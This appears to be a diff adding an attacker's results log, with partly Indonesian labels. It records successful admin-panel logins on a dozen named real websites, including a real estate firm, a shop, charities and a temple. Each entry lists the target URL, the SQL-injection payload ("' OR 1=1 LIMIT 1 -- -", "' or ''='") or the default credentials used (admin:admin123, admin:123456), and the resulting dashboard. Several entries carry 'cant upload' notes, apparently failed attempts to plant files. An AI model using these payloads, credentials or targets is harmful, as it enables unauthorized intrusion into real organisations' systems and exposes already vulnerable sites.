@@ -1,0 +1,109 @@
+
+ Date: 2026-11-18 10:06:58
+ Status: SQLI_BYPASS
+ Target: https://steirileedgemed.com/myadmin/login.php
+ Payload: ' OR 1=1 LIMIT 1 -- -+
+ Final URL: https://steirileedgemed.com/myadmin/index.php
+ Title: :::| MC Control Panel |:::
+ Bukti: marker autentikasi terlihat
+=============================================
+
+ Date: 2026-11-18 10:10:37
+ Status: SQLI_BYPASS
+ Target: https://shop.nakshatrasutra.com/admin/
+ Payload: ' OR 1=1 LIMIT 1 -- -+
+ Final URL: https://shop.nakshatrasutra.com/admin/dashboard.php
+ Title: Be Updated With Nakshatra Sutra
+ Bukti: cookie baru ['PHPSESSID'] + path berpindah
+=============================================
+
+ Date: 2026-11-18 10:15:43
+ Status: SQLI_BYPASS
+ Target: https://a.thebridgere.com/admin_panel/login.php
+ Payload: ' or ''='
+ Final URL: https://a.thebridgere.com/admin_panel/index.php
+ Title: The Bridge Real Estate
+ Bukti: marker autentikasi terlihat
+=============================================
+
+ Date: 2026-11-18 10:16:01
+ Status: SQLI_BYPASS
+ Target: https://thebridgere.com/admin_panel/login.php
+ Payload: ' or ''='
+ Final URL: https://thebridgere.com/admin_panel/index.php
+ Title: The Bridge Real Estate
+ Bukti: marker autentikasi terlihat
+=============================================
+
+ Date: 2026-11-18 10:16:16
+ Status: SQLI_BYPASS
+ Target: https://b.thebridgere.com/admin_panel/login.php
+ Payload: ' or ''='
+ Final URL: https://b.thebridgere.com/admin_panel/index.php
+ Title: The Bridge Real Estate
+ Bukti: marker autentikasi terlihat
+=============================================
+
+ Date: 2026-11-18 10:16:41
+ Status: SQLI_BYPASS
+ Target: https://yoursclub.org/console/login.php
+ Payload: ' OR 1=1 LIMIT 1 -- -+
+ Final URL: https://yoursclub.org/console/index.php
+ Title: Dashboard - YOURS MADHUPUR
+ Bukti: marker autentikasi terlihat
+=============================================
+
+ Date: 2026-11-18 10:23:09						(cant upload)
+ Status: SQLI_BYPASS
+ Target: https://watbangkhli.com/admin/login.php
+ Payload: ' OR 1=1 LIMIT 1 -- -+
+ Final URL: https://watbangkhli.com/admin/pages/dashboard/
+ Title: Dashboard
+ Bukti: marker autentikasi terlihat
+=============================================
+
+
+ Date: 2026-11-20 11:12:05						(cant upload)
+ Status: CREDENTIAL_BYPASS
+ Target: https://dbnegombo.com/admin/
+ Payload: admin:admin123
+ Final URL: https://dbnegombo.com/admin/dashboard.php
+ Title: Admin Dashboard
+ Bukti: marker autentikasi terlihat
+=============================================
+
+ Date: 2026-11-20 11:20:24						(cant upload)
+ Status: SQLI_BYPASS
+ Target: https://cvmtrust.org/console/login
+ Payload: ' OR 1=1 LIMIT 1 -- -+
+ Final URL: https://cvmtrust.org/console/index.php
+ Title: Dashboard - Chhotanagpur Vikas Manch
+ Bukti: marker autentikasi terlihat
+=============================================
+
+ Date: 2026-11-20 11:20:25						(cant upload)
+ Status: SQLI_BYPASS
+ Target: https://mail.cvmtrust.org/console/login.php
+ Payload: ' OR 1=1 LIMIT 1 -- -+
+ Final URL: https://mail.cvmtrust.org/console/index.php
+ Title: Dashboard - Chhotanagpur Vikas Manch
+ Bukti: marker autentikasi terlihat
+=============================================
+
+ Date: 2026-11-20 12:29:16
+ Status: CREDENTIAL_BYPASS
+ Target: https://dexi-mechpropellets.com/admin/login.php
+ Payload: CRED:admin
+ Final URL: https://dexi-mechpropellets.com/admin/index.php
+ Title: Admin - Blog Management
+ Bukti: marker autentikasi terlihat
+=============================================
+
+ Date: 2026-11-20 12:39:54						(cant upload)
+ Status: CREDENTIAL_BYPASS
+ Target: https://thescreeningroommiami.com/control/login.php
+ Payload: admin:123456
+ Final URL: https://thescreeningroommiami.com/control/index.php
+ Title: The Screening Room - Dashboard
+ Bukti: marker autentikasi terlihat
+=============================================
